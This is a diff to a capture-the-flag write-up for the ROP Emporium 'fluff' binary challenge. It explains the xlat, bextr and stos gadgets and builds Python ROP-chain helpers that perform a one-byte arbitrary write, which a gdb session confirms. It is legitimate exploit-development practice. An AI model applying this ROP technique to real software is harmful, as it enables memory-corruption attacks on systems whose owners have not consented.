@@ -108,7 +108,7 @@ In the script `exploit.py`, I named the questionable gadgets `gadget1` (`xlat`),
 `gadget2` (`bextr`), and `gadget3` (`stos`). Below I will describe in prose the
 usage of each until I have clear enough understanding to utilize them.
 
-#### gadget1
+#### gadget1 - XLAT - Table Look-up Translation
 
 Consider the following pseudocode from [XLAT/XLATB](https://www.felixcloutier.com/x86/xlat:xlatb):
 
@@ -124,12 +124,149 @@ FI;
 ```
 
 Knowing that this is a 64-bit architecture, we can ignore the `ds` register.
-Each call to `gadget1` will find the byte at the address stored in `rbx` at the
-offset in `al` and store that value in `al`.
+Each call to `gadget1` will find the byte at the address stored in `rbx` plus
+the offset in `al` and store that value in `al`.
 
-To be useful, we will need to be able to place arbitrary addresses into `ebx`
+To be useful, we will need to be able to place arbitrary addresses into `rbx`
 and set 1-byte indices in `al`.
 
-#### gadget2
+This gadget will let us ensure `eax` (including its lowest byte `al`) is
+zeroed:
 
-#### gadget3
+```sh
+0x0000000000400610: mov eax, 0; pop rbp; ret;
+```
+
+#### gadget2 - BEXTR - Bit Field Extract
+
+Usually my eyes glaze over at the sight of pseudocode in processor architecture
+manuals, but once again this depiction of [BEXTR](https://www.felixcloutier.com/x86/bextr)
+seems more readable than the prose explanation:
+
+```txt
+START := SRC2[7:0];
+LEN := SRC2[15:8];
+TEMP := ZERO_EXTEND_TO_512 (SRC1 );
+DEST := ZERO_EXTEND(TEMP[START+LEN -1: START]);
+ZF := (DEST = 0);
+```
+
+In this gadget, `rbx` is the DEST register; `rcx` is SRC1; and `rdx` is SRC2.
+Since that inconvenient `add    rcx,0x3ef2` occurs immediately before the
+`bextr`, this is our algorithm to set `rbx`:
+
+1. Pop the desired value of `rbx` minus `0x3ef2` into `rcx`. Cross your fingers
+we don't run into integer overflow/underflow and need to tweak it further.
+
+2. Pop a value into `rdx` where the low order byte (`dl`) is 0 and the next one
+(`dh`) is 64.
+
+3. With the setup described above, the gadget will do exactly what we want,
+right?
+
+#### gadget3 - STOS - Store String
+
+The [stos](https://www.felixcloutier.com/x86/stos:stosb:stosw:stosd:stosq)
+instruction with opcode `0xaa` has a straightforward description:
+
+> For 64-bit mode store AL at address RDI or EDI.
+
+Assuming we are successful at placing arbitrary bytes into `al` with gadget1, we
+can write them, one at a time, to addresses popped into `rdi` using gadget3.
+
+## Implementation
+
+The big picture is something like this: if we can use gadget2 to place values
+into `rbx`, then we can use gadget1 to place arbitrary bytes into `al`. With
+those prerequisites met, we can use gadget3 for arbitrary writes, one byte at a
+time.
+
+### Setting RBX
+
+I wrote the following nested Python3 function inside `rop_chain()` to set `rbp`.
+First I will try a ROP chain that only sets `rbp` to `0xdeadbeefdeadbeef` as a
+Proof of Concept that the most complicated component is working.
+
+```python
+    gadget2 = p64(0x40062a)         # pop rdx; pop rcx; add rcx,0x3ef2;
+                                    #  bextr rbx,rcx,rdx;ret
+
+    def set_rbx(rbx: int) -> bytes:
+        """Build gadget to set rbx to an arbitrary value."""
+        rcx = p64(rbx - 0x3ef2)     # TODO: bounds checking
+        rdx = p64(0x4000)           # 0x40 = 64 (length); 0x00 = 0 (start)
+        return gadget2 + rdx + rcx
+```
+
+It worked, but I couldn't copy-and-paste `gdb` output since it was running
+inside of `tmux`. That's an environmental infelicity I haven't yet figured out
+how to fix.
+
+### Setting AL
+
+Eventually we will want to write the string "flag.txt". For now, let's see if we
+can place the letter "f" (0x66) into `al`.
+
+Using `objdump -D fluff | less` and scrolling, I found a 0x66 at `4003c8` in the
+`.dynstr` section.
+
+This was my code for setting `al`, whose correctness I again verified in `gdb`:
+
+```python
+    PAD = p64(0xffffffffffffffff)
+
+    def zero_al() -> bytes:
+        """Zero out the 'al' register."""
+        # Place junk into rbp because there is a pop we don't need.
+        return zero_eax + PAD
+
+    def set_al(address: int) -> bytes:
+        """Set 'al' to the byte at 'address'."""
+        return zero_al() + set_rbx(address) + gadget1
+```
+
+### Arbitrary Writes
+
+Now we'll see if we can write that "f" to the `.data` section with gadget3.
+
+```python
+    def write_byte(source: int, destination: int) -> bytes:
+        """Write the byte at 'source' to 'destination'."""
+        return set_al(source) + pop_rdi + p64(destination) + gadget3
+
+    chain: bytes = b"F" * offset    # "F" padding in honor of fluff
+    chain += (
+        #set_rbx(0xdeadbeefdeadbeef)
+        #set_al(0x4003c8)
+        write_byte(0x4003c8, 0x601028)
+    )
+```
+
+The first run scared me because I had omitted gadget3 from `write_byte()`, but
+after finding the error, I verified that the arbitrary write worked. Since I
+can't copy-and-paste, for your viewing pleasure I will hand jam a simplified
+`gdb` debugging session:
+
+```gdb
+(gdb) disass questionableGadgets
+Dump of assembler code for function questionableGadgets:
+   0x0000000000400638 <+16>:    ret
+=> 0x0000000000400639 <+17>:    stos   %al,(%rdi)
+   0x000000000040063a <+18>:    ret
+End of assembler dump.
+
+(gdb) i r
+rdi            0x601028            6295592
+
+(gdb) x/1c 0x601028
+0x601028:       0 '\000'
+
+(gdb) ni
+0x000000000040063a in questionableGadgets ()
+
+(gdb) x/1c 0x601028
+0x601028:       102 'f'
+```
+
+Success! Now if we can find readable addresses for the other characters in
+"flag.txt", we can theoretically complete the ROP chain and print the flag.
